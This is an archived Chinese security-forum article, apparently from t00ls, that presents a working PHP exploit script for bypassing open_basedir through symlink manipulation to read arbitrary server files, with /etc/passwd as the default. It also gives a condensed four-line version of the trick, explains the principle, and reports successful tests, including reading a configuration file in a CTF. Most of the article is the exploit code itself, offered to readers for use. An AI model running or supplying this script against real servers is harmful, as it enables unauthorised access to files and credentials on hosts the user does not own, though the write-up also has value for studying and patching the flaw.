@@ -1,0 +1,277 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>php5绕过open_basedir读文件脚本</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>php5绕过open_basedir读文件脚本</h1>
+
+<div class="meta">
+
+作者：ph12h0n
+
+<br>
+
+发布时间：2014-12-25 21:22:05
+
+<br>
+
+浏览：5145
+
+&nbsp;&nbsp;
+
+评论：1
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">php5绕过open_basedir读文件脚本</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2014-12-25 21:22:05</span>
+<span class="meta_comments"><a href="articles-28860.html#comments">1</a></span>
+                        <span class="meta_author"><a href="members-profile-6566.html" title="ph12h0n" rel="author" class="article-meta-data"><i class="fa fa-user"></i>ph12h0n</a></span>
+                        <span class="meta_eyes">5145</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">前段时间的文章了，老君让我转过来，在土司留个档，没看过的也可以看看~~<br>
+<br>
+&nbsp; &nbsp; 这是前段时间写的代码了（<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.weibo.com%2F1074745063%2FByAPqj7s0" target="_blank">http://www.weibo.com/1074745063/ByAPqj7s0</a>），最近一直忙着和几个同学一起做非安全类的创业项目。所以也没拿到JAE、SAE测试一下。 <br>
+<br>
+&nbsp; &nbsp; 漏洞很久之前（大概5年前）被提出来了，但并不是php代码上的问题，所以问题一直存在，直到现在。我一直没留意，后来yaseng告诉我的，他测试了好像5.5都可以。 <br>
+<br>
+&nbsp; &nbsp; 他在评论里发过了：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fzone.wooyun.org%2Fcontent%2F17131" target="_blank">http://zone.wooyun.org/content/17131</a>，漏洞详情在这里<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fcxsecurity.com%2Fissue%2FWLB-2009110068" target="_blank">http://cxsecurity.com/issue/WLB-2009110068</a>。 <br>
+<br>
+&nbsp; &nbsp; 给出我写的EXP。<font color="Red"><strong>在这里我说一句，我这个exp实际上只是个POC，遇到不同环境可能就不能用了，所以失败也别怪我的exp，很可能是环境不同，你自己需要对exp进行调整，要是不会那也不能怪我，原理我在文章里都写明了。</strong></font><br>
+<br>
+<strong>环境我说明一下：<br>
+1.windows下可能不能跨盘，win2003上没有symlink函数，所以也不能用<br>
+2.symlink函数不能被禁用，但你可以找替代函数<br>
+3.本文件所在目录需要有写权限，如果没有自行修改为有写权限的目录</strong><div id="code0"><pre><code class="php">&lt;?php<br>
+/*<br>
+* by phithon<br>
+* From [url]http://www.leavesongs.com[/url]<br>
+* detail: [url]http://cxsecurity.com/issue/WLB-2009110068[/url]<br>
+*/<br>
+header('content-type: text/plain');<br>
+error_reporting(-1);<br>
+ini_set('display_errors', TRUE);<br>
+printf("open_basedir: %s\nphp_version: %s\n", ini_get('open_basedir'), phpversion());<br>
+printf("disable_functions: %s\n", ini_get('disable_functions'));<br>
+$file = str_replace('\\', '/', isset($_REQUEST['file']) ? $_REQUEST['file'] : '/etc/passwd');<br>
+$relat_file = getRelativePath(__FILE__, $file);<br>
+$paths = explode('/', $file);<br>
+$name = mt_rand() % 999;<br>
+$exp = getRandStr();<br>
+mkdir($name);<br>
+chdir($name);<br>
+for($i = 1 ; $i &lt; count($paths) - 1 ; $i++){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; mkdir($paths[$i]);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; chdir($paths[$i]);<br>
+}<br>
+mkdir($paths[$i]);<br>
+for ($i -= 1; $i &gt; 0; $i--) { <br>
+&nbsp; &nbsp; &nbsp; &nbsp; chdir('..');<br>
+}<br>
+$paths = explode('/', $relat_file);<br>
+$j = 0;<br>
+for ($i = 0; $paths[$i] == '..'; $i++) { <br>
+&nbsp; &nbsp; &nbsp; &nbsp; mkdir($name);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; chdir($name);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $j++;<br>
+}<br>
+for ($i = 0; $i &lt;= $j; $i++) { <br>
+&nbsp; &nbsp; &nbsp; &nbsp; chdir('..');<br>
+}<br>
+$tmp = array_fill(0, $j + 1, $name);<br>
+symlink(implode('/', $tmp), 'tmplink');<br>
+$tmp = array_fill(0, $j, '..');<br>
+symlink('tmplink/' . implode('/', $tmp) . $file, $exp);<br>
+unlink('tmplink');<br>
+mkdir('tmplink');<br>
+delfile($name);<br>
+$exp = dirname($_SERVER['SCRIPT_NAME']) . "/{$exp}";<br>
+$exp = "http://{$_SERVER['SERVER_NAME']}{$exp}";<br>
+echo "\n-----------------content---------------\n\n";<br>
+echo file_get_contents($exp);<br>
+delfile('tmplink');<br>
+<br>
+function getRelativePath($from, $to) {<br>
+&nbsp;&nbsp;// some compatibility fixes for Windows paths<br>
+&nbsp;&nbsp;$from = rtrim($from, '\/') . '/';<br>
+&nbsp;&nbsp;$from = str_replace('\\', '/', $from);<br>
+&nbsp;&nbsp;$to&nbsp; &nbsp;= str_replace('\\', '/', $to);<br>
+<br>
+&nbsp;&nbsp;$from&nbsp; &nbsp;= explode('/', $from);<br>
+&nbsp;&nbsp;$to&nbsp; &nbsp;&nbsp;&nbsp;= explode('/', $to);<br>
+&nbsp;&nbsp;$relPath&nbsp;&nbsp;= $to;<br>
+<br>
+&nbsp;&nbsp;foreach($from as $depth =&gt; $dir) {<br>
+&nbsp; &nbsp; // find first non-matching dir<br>
+&nbsp; &nbsp; if($dir === $to[$depth]) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;// ignore this directory<br>
+&nbsp; &nbsp;&nbsp; &nbsp;array_shift($relPath);<br>
+&nbsp; &nbsp; } else {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;// get number of remaining dirs to $from<br>
+&nbsp; &nbsp;&nbsp; &nbsp;$remaining = count($from) - $depth;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;if($remaining &gt; 1) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;// add traversals up to first matching dir<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$padLength = (count($relPath) + $remaining - 1) * -1;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$relPath = array_pad($relPath, $padLength, '..');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;break;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;} else {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$relPath[0] = './' . $relPath[0];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp; }<br>
+&nbsp;&nbsp;}<br>
+&nbsp;&nbsp;return implode('/', $relPath);<br>
+}<br>
+<br>
+function delfile($deldir){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if (@is_file($deldir)) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; @chmod($deldir,0777);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return @unlink($deldir);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }else if(@is_dir($deldir)){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if(($mydir = @opendir($deldir)) == NULL) return false;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; while(false !== ($file = @readdir($mydir)))<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $name = File_Str($deldir.'/'.$file);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if(($file!='.') &amp;&amp; ($file!='..')){delfile($name);}<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; } <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; @closedir($mydir);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; @chmod($deldir,0777);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return @rmdir($deldir) ? true : false;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+}<br>
+<br>
+function File_Str($string)<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; return str_replace('//','/',str_replace('\\','/',$string));<br>
+}<br>
+<br>
+function getRandStr($length = 6) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $chars = 'abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $randStr = '';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; for ($i = 0; $i &lt; $length; $i++) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $randStr .= substr($chars, mt_rand(0, strlen($chars) - 1), 1);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; return $randStr;<br>
+}</code></pre></div>如我们欲读取/etc/passwd。其实原理就是创建一个链接文件x，用相对路径指向a/a/a/a，再创建一个链接文件exp指向x/../../../etc/passwd。其实指向的就是a/a/a/a/../../../etc/passwd，其实就是./etc/passwd。这时候删除x，再创建一个x目录，但exp还是指向x/../../../etc/passwd，所以就成功跨到/etc/passwd了。 <br>
+<br>
+&nbsp; &nbsp; 精华就是这四句：<div id="code1"><pre><code class="php">symlink("abc/abc/abc/abc","tmplink"); <br>
+symlink("tmplink/../../../etc/passwd", "exploit"); <br>
+unlink("tmplink"); <br>
+mkdir("tmplink");</code></pre></div>我们访问http://xxx/exp，如果服务器支持链接文件的访问，那么就能读到/etc/passwd。 <br>
+<br>
+&nbsp; &nbsp; 其中并没有任何操作触发open_basedir，但达到的效果就是绕过了open_basedir读取任意文件。错误不在php，但又不知道把错误归结到谁头上，所以php一直未管这个问题。 <br>
+<br>
+&nbsp; &nbsp; 我在我的VPS（php5.3.28 + nginx）和树莓派（php 5.4.4 + nginx）上都测试过，成功读取。 <br>
+<br>
+&nbsp; &nbsp; 树莓派测试： <br>
+<br>
+&nbsp; &nbsp; <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1412/14122521221367a757183aa10f.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1412/14122521221367a757183aa10f.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+&nbsp; &nbsp; <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1412/14122521229042feead0e0f901.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1412/14122521229042feead0e0f901.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+&nbsp; &nbsp; 相比于5.3 XML那个洞（那个很多文件读不了），这个成功率还是比较稳的，很多文件都能读。而且版本没要求，危害比较大。 <br>
+<br>
+&nbsp; &nbsp; 前几天成信的CTF，试了下这个脚本，apache也可以读取，当时读了读kali机子的/etc/httpd/conf/httpd.conf，没啥收获。发现没旁站，流量是通过网关转发的。 <br>
+<br>
+&nbsp; &nbsp; <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1412/1412252123e71852a14c91c4ab.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1412/1412252123e71852a14c91c4ab.jpg" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/65/66_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6566.html"><span>ph12h0n</span></a><span class="posts">40篇文章</span><span class="posts">338篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                        <a href="http://weibo.com/101yx" target="_blank"></a><li><a href="http://weibo.com/101yx" target="_blank"><img src="/images/share/ico_qqweibo.png" alt="http://weibo.com/101yx" style="vertical-align:text-top;"></a></li>        </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
